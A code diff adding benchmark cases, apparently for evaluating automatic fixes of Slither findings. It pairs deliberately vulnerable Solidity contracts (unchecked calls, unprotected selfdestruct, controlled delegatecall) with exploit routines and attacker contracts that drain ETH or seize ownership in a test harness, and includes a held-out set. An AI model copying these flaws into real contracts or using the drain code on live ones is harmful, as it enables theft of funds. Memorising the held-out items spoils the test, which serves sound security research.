@@ -1004,3 +1004,314 @@ contract FakeToken {
     },
   },
 ];
+
+// Wave 2: cases for five more rule families (dropped low-level call / send results, missing zero-address checks,
+// unprotected selfdestruct, caller-chosen delegatecall). Both sets were written before the rules, and the held-out
+// set was not looked at while the rules were written; the first scores are kept in the docs.
+export const WAVE2 = [
+  {
+    name: 'unchecked low-level call: the balance is zeroed although the ETH never left',
+    finding: { tool: 'slither', rule: 'unchecked-lowlevel', severity: 'medium' },
+    source: `pragma solidity ^0.8.20;
+contract Escrow {
+    mapping(address => uint256) public pending;
+    function deposit(address to) external payable { pending[to] += msg.value; }
+    function release() external {
+        uint256 a = pending[msg.sender];
+        pending[msg.sender] = 0;
+        payable(msg.sender).call{value: a}(""); // @bench-finding
+    }
+}
+contract Rejecter {
+    Escrow public e;
+    constructor(Escrow x) { e = x; }
+    function pull() external { e.release(); }
+}`,
+    async exploit(env) {
+      const e = await env.deploy('Escrow');
+      const r = await env.deploy('Rejecter', [e.address]);
+      await e.send('alice', 'deposit', [r.address], E);
+      await env.ok(r.send('alice', 'pull'));
+      return (await e.call('pending', [r.address])) === 0n && (await env.balance(e.address)) === E;
+    },
+    async works(env) {
+      const e = await env.deploy('Escrow');
+      await e.send('alice', 'deposit', [env.addr('mallory')], E);
+      const before = await env.balance('mallory');
+      if (!(await env.ok(e.send('mallory', 'release')))) return false;
+      return (await env.balance('mallory')) - before === E;
+    },
+  },
+  {
+    name: 'unchecked send: a refund marked as paid when send() returned false',
+    finding: { tool: 'slither', rule: 'unchecked-send', severity: 'medium' },
+    source: `pragma solidity ^0.8.20;
+contract Tickets {
+    mapping(address => uint256) public paid;
+    function buy() external payable { paid[msg.sender] += msg.value; }
+    function refund() external {
+        uint256 a = paid[msg.sender];
+        paid[msg.sender] = 0;
+        payable(msg.sender).send(a); // @bench-finding
+    }
+}
+contract Buyer {
+    Tickets public t;
+    constructor(Tickets x) { t = x; }
+    function buy() external payable { t.buy{value: msg.value}(); }
+    function back() external { t.refund(); }
+    receive() external payable { revert("no"); }
+}`,
+    async exploit(env) {
+      const t = await env.deploy('Tickets');
+      const b = await env.deploy('Buyer', [t.address]);
+      await b.send('alice', 'buy', [], E);
+      await env.ok(b.send('alice', 'back'));
+      return (await t.call('paid', [b.address])) === 0n && (await env.balance(t.address)) === E;
+    },
+    async works(env) {
+      const t = await env.deploy('Tickets');
+      await t.send('mallory', 'buy', [], E);
+      const before = await env.balance('mallory');
+      if (!(await env.ok(t.send('mallory', 'refund')))) return false;
+      return (await env.balance('mallory')) - before === E;
+    },
+  },
+  {
+    name: 'missing zero check: the fee receiver can be set to address(0) and the fees are burned',
+    finding: { tool: 'slither', rule: 'missing-zero-check', severity: 'low' },
+    source: `pragma solidity ^0.8.20;
+contract FeeBox {
+    address public owner;
+    address public treasury;
+    constructor(address t) { owner = msg.sender; treasury = t; }
+    receive() external payable {}
+    function setTreasury(address t) external {
+        require(msg.sender == owner, "owner");
+        treasury = t; // @bench-finding
+    }
+    function collect() external { payable(treasury).transfer(address(this).balance); }
+}`,
+    async exploit(env) {
+      const f = await env.deploy('FeeBox', [env.addr('alice')], 'alice');
+      await f.sendValue('mallory', E);
+      if (!(await env.ok(f.send('alice', 'setTreasury', ['0x' + '00'.repeat(20)])))) return false;
+      await env.ok(f.send('mallory', 'collect'));
+      return (await env.balance('0x' + '00'.repeat(20))) === E;
+    },
+    async works(env) {
+      const f = await env.deploy('FeeBox', [env.addr('alice')], 'alice');
+      await f.sendValue('mallory', E);
+      const to = '0x000000000000000000000000000000000000bEEF';
+      if (!(await env.ok(f.send('alice', 'setTreasury', [to])))) return false;
+      if (!(await env.ok(f.send('mallory', 'collect')))) return false;
+      return (await env.balance(to)) === E;
+    },
+  },
+  {
+    name: 'unprotected selfdestruct: anyone can close the contract and take its ETH',
+    finding: { tool: 'slither', rule: 'suicidal', severity: 'high' },
+    source: `pragma solidity ^0.8.20;
+contract Piggy {
+    address public owner;
+    constructor() { owner = msg.sender; }
+    receive() external payable {}
+    function close() external {
+        selfdestruct(payable(msg.sender)); // @bench-finding
+    }
+}`,
+    async exploit(env) {
+      const p = await env.deploy('Piggy', [], 'alice');
+      await p.sendValue('alice', 3n * E);
+      const before = await env.balance('mallory');
+      await env.ok(p.send('mallory', 'close'));
+      return (await env.balance('mallory')) > before;
+    },
+    async works(env) {
+      const p = await env.deploy('Piggy', [], 'alice');
+      await p.sendValue('mallory', 3n * E);
+      const before = await env.balance('alice');
+      if (!(await env.ok(p.send('alice', 'close')))) return false;
+      return (await env.balance('alice')) - before === 3n * E;
+    },
+  },
+  {
+    name: 'controlled delegatecall: a caller-chosen target rewrites the owner slot',
+    finding: { tool: 'slither', rule: 'controlled-delegatecall', severity: 'high' },
+    source: `pragma solidity ^0.8.20;
+contract Hub {
+    address public owner;
+    constructor() { owner = msg.sender; }
+    receive() external payable {}
+    function run(address target, bytes calldata data) external {
+        (bool ok, ) = target.delegatecall(data); // @bench-finding
+        require(ok, "call failed");
+    }
+    function withdraw(address payable to, uint256 a) external { require(msg.sender == owner, "owner"); to.transfer(a); }
+}
+contract Takeover { address public owner; function pwn() external { owner = msg.sender; } }
+contract Mallet {
+    function go(Hub h, Takeover t, address payable to) external {
+        h.run(address(t), abi.encodeWithSignature("pwn()"));
+        h.withdraw(to, address(h).balance);
+    }
+}
+contract Plugin { event Ping(uint256 n); function ping() external { emit Ping(1); } }`,
+    async exploit(env) {
+      const h = await env.deploy('Hub', [], 'alice');
+      await h.sendValue('alice', 4n * E);
+      const t = await env.deploy('Takeover');
+      const m = await env.deploy('Mallet', [], 'mallory');
+      const before = await env.balance('mallory');
+      await env.ok(m.send('mallory', 'go', [h.address, t.address, env.addr('mallory')]));
+      return (await env.balance('mallory')) > before;
+    },
+    async works(env) {
+      const h = await env.deploy('Hub', [], 'alice');
+      const p = await env.deploy('Plugin');
+      return env.ok(h.send('alice', 'run', [p.address, '0x5c36b186'])); // ping()
+    },
+  },
+];
+
+export const WAVE2_HELD_OUT = [
+  {
+    name: 'unchecked low-level call through a named payable variable, with a gas option',
+    finding: { tool: 'slither', rule: 'unchecked-lowlevel', severity: 'medium' },
+    source: `pragma solidity ^0.8.20;
+contract Owed {
+    mapping(address => uint256) public owed;
+    function credit(address who) external payable { owed[who] += msg.value; }
+    function claim() external {
+        uint256 a = owed[msg.sender];
+        owed[msg.sender] = 0;
+        address payable who = payable(msg.sender);
+        who.call{value: a, gas: 100000}(""); // @bench-finding
+    }
+}
+contract NoReceive {
+    Owed public o;
+    constructor(Owed x) { o = x; }
+    function take() external { o.claim(); }
+}`,
+    async exploit(env) {
+      const o = await env.deploy('Owed');
+      const n = await env.deploy('NoReceive', [o.address]);
+      await o.send('alice', 'credit', [n.address], E);
+      await env.ok(n.send('alice', 'take'));
+      return (await o.call('owed', [n.address])) === 0n && (await env.balance(o.address)) === E;
+    },
+    async works(env) {
+      const o = await env.deploy('Owed');
+      await o.send('alice', 'credit', [env.addr('mallory')], E);
+      const before = await env.balance('mallory');
+      if (!(await env.ok(o.send('mallory', 'claim')))) return false;
+      return (await env.balance('mallory')) - before === E;
+    },
+  },
+  {
+    name: 'unchecked low-level token call: credit given when transferFrom reverted inside call()',
+    finding: { tool: 'slither', rule: 'unchecked-lowlevel', severity: 'medium' },
+    source: `pragma solidity ^0.8.20;
+${ERC20_MIN}
+contract LowVault {
+    address public token;
+    mapping(address => uint256) public credit;
+    constructor(address t) { token = t; }
+    function deposit(uint256 a) external {
+        token.call(abi.encodeWithSignature("transferFrom(address,address,uint256)", msg.sender, address(this), a)); // @bench-finding
+        credit[msg.sender] += a;
+    }
+}`,
+    async exploit(env) {
+      const c = await env.deploy('Coin');
+      const v = await env.deploy('LowVault', [c.address]);
+      await env.ok(v.send('mallory', 'deposit', [100n * E]));
+      return (await v.call('credit', [env.addr('mallory')])) > 0n;
+    },
+    async works(env) {
+      const c = await env.deploy('Coin');
+      const v = await env.deploy('LowVault', [c.address]);
+      await c.send('alice', 'mint', [env.addr('alice'), 5n * E]);
+      await c.send('alice', 'approve', [v.address, 5n * E]);
+      if (!(await env.ok(v.send('alice', 'deposit', [5n * E])))) return false;
+      return (await v.call('credit', [env.addr('alice')])) === 5n * E && (await c.call('balanceOf', [v.address])) === 5n * E;
+    },
+  },
+  {
+    name: 'missing zero check in a constructor: an admin of address(0) locks the contract for good',
+    finding: { tool: 'slither', rule: 'missing-zero-check', severity: 'low' },
+    source: `pragma solidity ^0.8.20;
+contract Registry {
+    address public admin;
+    mapping(bytes32 => address) public entries;
+    constructor(address _admin) {
+        admin = _admin; // @bench-finding
+    }
+    function set(bytes32 k, address v) external { require(msg.sender == admin, "admin"); entries[k] = v; }
+}`,
+    async exploit(env) { return env.ok(env.deploy('Registry', ['0x' + '00'.repeat(20)])); },
+    async works(env) {
+      const r = await env.deploy('Registry', [env.addr('alice')]);
+      return env.ok(r.send('alice', 'set', ['0x' + '11'.repeat(32), env.addr('mallory')]));
+    },
+  },
+  {
+    name: 'unprotected selfdestruct in an Ownable-style contract (owner() getter, multi-line header)',
+    finding: { tool: 'slither', rule: 'suicidal', severity: 'high' },
+    source: `pragma solidity ^0.8.20;
+abstract contract Owned2 {
+    address private _o;
+    constructor() { _o = msg.sender; }
+    function owner() public view returns (address) { return _o; }
+}
+contract Shop is Owned2 {
+    receive() external payable {}
+    function shutdown(
+        address payable to
+    ) external {
+        selfdestruct(to); // @bench-finding
+    }
+}`,
+    async exploit(env) {
+      const s = await env.deploy('Shop', [], 'alice');
+      await s.sendValue('alice', 2n * E);
+      const before = await env.balance('mallory');
+      await env.ok(s.send('mallory', 'shutdown', [env.addr('mallory')]));
+      return (await env.balance('mallory')) > before;
+    },
+    async works(env) {
+      const s = await env.deploy('Shop', [], 'alice');
+      await s.sendValue('mallory', 2n * E);
+      const to = '0x000000000000000000000000000000000000bEEF';
+      if (!(await env.ok(s.send('alice', 'shutdown', [to])))) return false;
+      return (await env.balance(to)) === 2n * E;
+    },
+  },
+  {
+    name: 'controlled delegatecall in a contract with no owner (no safe mechanical fix exists)',
+    finding: { tool: 'slither', rule: 'controlled-delegatecall', severity: 'high' },
+    source: `pragma solidity ^0.8.20;
+contract OpenRouter {
+    receive() external payable {}
+    function exec(address target, bytes calldata data) external {
+        (bool ok, ) = target.delegatecall(data); // @bench-finding
+        require(ok, "failed");
+    }
+}
+contract Drain { function out(address payable to) external { to.transfer(address(this).balance); } }
+contract Robber {
+    function go(OpenRouter r, Drain d, address payable to) external { r.exec(address(d), abi.encodeWithSignature("out(address)", to)); }
+}`,
+    async exploit(env) {
+      const r = await env.deploy('OpenRouter');
+      await r.sendValue('alice', E);
+      const d = await env.deploy('Drain');
+      const x = await env.deploy('Robber', [], 'mallory');
+      const before = await env.balance('mallory');
+      await env.ok(x.send('mallory', 'go', [r.address, d.address, env.addr('mallory')]));
+      return (await env.balance('mallory')) > before;
+    },
+    async works() { return true; },
+  },
+];
